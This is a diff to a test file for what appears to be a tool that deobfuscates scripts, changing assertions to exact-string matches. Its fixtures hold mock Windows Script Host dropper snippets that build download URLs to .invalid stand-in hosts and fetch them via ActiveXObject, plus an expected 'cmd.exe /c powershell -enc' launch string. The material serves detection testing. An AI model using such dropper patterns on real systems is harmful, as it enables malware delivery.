@@ -514,13 +514,15 @@ const jsWith = (text, tag) => {
   return { c: d._findJScriptObfuscationCandidates(text, { formatTag: tag, keepAll: true }), b, d };
 };
 const resolvedOf = (c) => (c[0] ? c[0].resolved.map(r => (typeof r === 'string' ? r : r.v)) : []);
+// Is `v` one of the strings resolved (the whole string, not a part)?
+const resolvedHas = (c, v) => resolvedOf(c).some(x => x === v);
 const allLayerText = (c) => { const out = []; const w = (ls) => { for (const l of ls || []) { out.push(l.text || l.code); w(l.layers); } }; for (const x of c) w(x.layers); return out.join('\n'); };
 
 test('gate: a WSH dropper the sniff tagged bash, VBScript or plain text is evaluated', () => {
   const src = 'var u = "ht" + "tp://dl.example" + ".invalid/a.exe";\nvar x = new ActiveXObject("MSXML2.XMLHTTP");\nx.open("GET", u, false);\n';
   for (const tag of ['bash', 'vbs', 'plaintext', 'ruby']) {
     const { c } = jsWith(src, tag);
-    assert.ok(resolvedOf(c).includes('http://dl.example.invalid/a.exe'), tag + ': ' + JSON.stringify(resolvedOf(c)));
+    assert.ok(resolvedHas(c, 'http://dl.example.invalid/a.exe'), tag + ': ' + JSON.stringify(resolvedOf(c)));
   }
 });
 
@@ -538,7 +540,7 @@ test('gate: text that does not read as JavaScript is not evaluated', () => {
 test('gate: a module that the parser reads in part still counts as JavaScript', () => {
   const src = "import fs from 'fs';\nimport { join } from 'path';\nexport default function f() {}\nvar h = 'ht' + 'tp://' + 'mod.example.invalid/x';\n";
   const { c } = jsWith(src, 'plaintext');
-  assert.ok(resolvedOf(c).includes('http://mod.example.invalid/x'), JSON.stringify(resolvedOf(c)));
+  assert.ok(resolvedHas(c, 'http://mod.example.invalid/x'), JSON.stringify(resolvedOf(c)));
   assert.equal(c[0].counts.dropped, 3);
   assert.ok(c[0].counts.droppedWhy.some(([w]) => w === 'import'), JSON.stringify(c[0].counts.droppedWhy));
 });
@@ -554,7 +556,7 @@ test('size: code is counted, not the literals or the comments it carries', () =>
   // A dropper padded with a megabyte of comments runs on the whole budget.
   const pad = '/*' + ' pad'.repeat(300000) + '*/\nvar u = "ht" + "tp://pad.example" + ".invalid/p";\nWScript.Echo(u);\n';
   const { c, b } = jsWith(pad, 'js');
-  assert.ok(resolvedOf(c).includes('http://pad.example.invalid/p'));
+  assert.ok(resolvedHas(c, 'http://pad.example.invalid/p'));
   assert.equal(b.maxSteps, SE.makeBudget().maxSteps, 'not a quarter');
   // PowerShell and VBScript: their own quotes and comments.
   assert.equal(SE.codeSize("$a = 'it''s' # c\n<# block #>\n@'\nhere\n'@\n", 'ps').literal, 5 + 10);
@@ -575,7 +577,7 @@ test('loops: a download-polling loop ends, and what follows its unknown branch i
   const { c, b } = jsWith(src, 'js');
   assert.equal(c[0].stopped, null);
   assert.ok(b.steps < 200000, 'steps ' + b.steps);
-  assert.ok(resolvedOf(c).includes('cmd.exe /c powershell -enc AAAA'), JSON.stringify(resolvedOf(c)));
+  assert.ok(resolvedHas(c, 'cmd.exe /c powershell -enc AAAA'), JSON.stringify(resolvedOf(c)));
   assert.ok(c[0].counts.notModeled.some(([n]) => n === 'host:wscript.Sleep'));
 });
 
@@ -600,7 +602,7 @@ test('loops: a loop cut short leaves what it wrote unknown, not half-built', () 
   assert.equal(c[0].stopped, null, 'the script goes on after the loop');
   const layers = allLayerText(c);
   assert.ok(!/aaa|bbb|ccc/.test(layers), 'no half-built value is run: ' + layers.slice(0, 80));
-  assert.ok(resolvedOf(c).includes('after'));
+  assert.ok(resolvedHas(c, 'after'));
 });
 
 test('loops: the code a busy loop stands in front of is still read', () => {
@@ -613,7 +615,7 @@ test('loops: the code a busy loop stands in front of is still read', () => {
 test('loops: a switch on an unknown value does not end the list around it', () => {
   const src = 'switch (WScript.Arguments.length) { case 1: x = 1; break; default: x = 2; }\nvar tail = "ta" + "il-" + "read";';
   const { c } = jsWith(src, 'js');
-  assert.ok(resolvedOf(c).includes('tail-read'), JSON.stringify(resolvedOf(c)));
+  assert.ok(resolvedHas(c, 'tail-read'), JSON.stringify(resolvedOf(c)));
 });
 
 test('loops: a long string read in a decoder loop is not charged on every pass', () => {
@@ -678,15 +680,15 @@ test('loops: a function whose loop was cut short returns an unknown value, not u
   const src = 'var g = false; function f() { for (;;) { if (g) return "x"; } } eval("1"); var r = f() + "-tail"; var q = "q" + "q";';
   const { c } = jsWith(src, 'js');
   assert.equal(c[0].counts.loopsCut, 1);
-  assert.ok(!resolvedOf(c).includes('undefined-tail'), JSON.stringify(resolvedOf(c)));
-  assert.ok(resolvedOf(c).includes('qq'));
+  assert.ok(!resolvedHas(c, 'undefined-tail'), JSON.stringify(resolvedOf(c)));
+  assert.ok(resolvedHas(c, 'qq'));
 });
 
 test('loops: a return inside a function called from a fixed loop does not end the loop', () => {
   // The loop ends by its own break; the unknown return is the callee's.
   const src = 'function h(v) { if (WScript.Arguments.length) return 0; return v; }\nvar i = 0, s = ""; for (;;) { i++; h(i); s += "ab"; if (i >= 3) break; }\nvar out = s + "!";';
   const { c } = jsWith(src, 'js');
-  assert.ok(resolvedOf(c).includes('ababab!'), JSON.stringify(resolvedOf(c)));
+  assert.ok(resolvedHas(c, 'ababab!'), JSON.stringify(resolvedOf(c)));
 });
 
 test('gate: text too dense to read as JavaScript leaves the file\'s budget to its own language', async () => {
